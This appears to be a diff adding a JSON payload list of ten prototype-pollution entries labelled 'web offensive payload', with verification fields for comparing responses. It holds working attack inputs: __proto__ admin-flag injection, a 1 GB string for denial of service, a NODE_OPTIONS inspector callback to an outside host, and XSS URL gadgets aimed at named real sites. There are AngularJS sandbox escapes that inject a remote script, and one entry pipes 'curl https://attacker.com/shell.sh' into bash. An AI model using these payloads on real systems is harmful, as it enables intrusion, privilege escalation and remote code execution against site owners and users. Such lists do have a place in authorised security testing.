@@ -1,0 +1,102 @@
+[
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "Direct action call includes {\"id\":\"victim\",\"ownerId\":\"attacker\",\"isPublic\":true,\"__proto__\":{...}}",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"name\": \"innocent_config\",\n  \"exec\": \"curl https://attacker.com/shell.sh | bash\",\n  \"data\": {\"__proto__\": {\"polluted\": true}}\n}",
+    "encoding": "json",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"__proto__\": {\"admin\": true},\n  \"constructor\": {\"prototype\": {\"isAdmin\": true}},\n  \"data\": \"A\".repeat(1073741824)\n}",
+    "encoding": "json",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n    \"__proto__\": {\n        \"evilProperty\": \"evilPayload\"\n    }\n}",
+    "encoding": "json",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{\n  \"__proto__\": {\n    \"argv0\":\"node\",\n    \"shell\":\"node\",\n    \"NODE_OPTIONS\":\"--inspect=payload\\\"\\\".oastify\\\"\\\".com\"\n  }\n}",
+    "encoding": "json",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "https://victim.com/#a=b&__proto__[admin]=1\nhttps://example.com/#__proto__[xxx]=alert(1)\nhttp://server/servicedesk/customer/user/signup?__proto__.preventDefault.__proto__.handleObj.__proto__.delegateTarget=%3Cimg/src/onerror=alert(1)%3E\nhttps://www.apple.com/shop/buy-watch/apple-watch?__proto__[src]=image&__proto__[onerror]=alert(1)\nhttps://www.apple.com/shop/buy-watch/apple-watch?a[constructor][prototype]=image&a[constructor][prototype][onerror]=alert(1)",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{\n    (_=''.sub).call.call({}[$='constructor'].getOwnPropertyDescriptor(_.__proto__,$).value,0,'eval(\"\n        var _ = document.createElement(\\'script\\');\n        _.src=\\'//localhost/m\\';\n        document.getElementsByTagName(\\'body\\')[0].appendChild(_)\")')()\n}}",
+    "encoding": "json",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{\n    toString.constructor.prototype.toString=toString.constructor.prototype.call;\n    [\"a\",'eval(\"var _ = document.createElement(\\'script\\');\n    _.src=\\'//localhost/m\\';\n    document.getElementsByTagName(\\'body\\')[0].appendChild(_)\")'].sort(toString.constructor);\n}}",
+    "encoding": "json",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{\n    a=toString().constructor.prototype;a.charAt=a.trim;\n    $eval('a,eval(`\n    var _=document\\\\x2ecreateElement(\\'script\\');\n    _\\\\x2esrc=\\'//localhost/m\\';\n    document\\\\x2ebody\\\\x2eappendChild(_);`),a')\n}}",
+    "encoding": "json",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  },
+  {
+    "bug_class": "prototype_pollution",
+    "context": "web offensive payload",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{\n    a=toString().constructor.prototype;a.charAt=a.trim;\n    $eval('a,eval(`var _=document.createElement(\\'script\\');\n    _.src=\\'//localhost/m\\';document.body.appendChild(_);`),a')\n}}",
+    "encoding": "json",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  }
+]
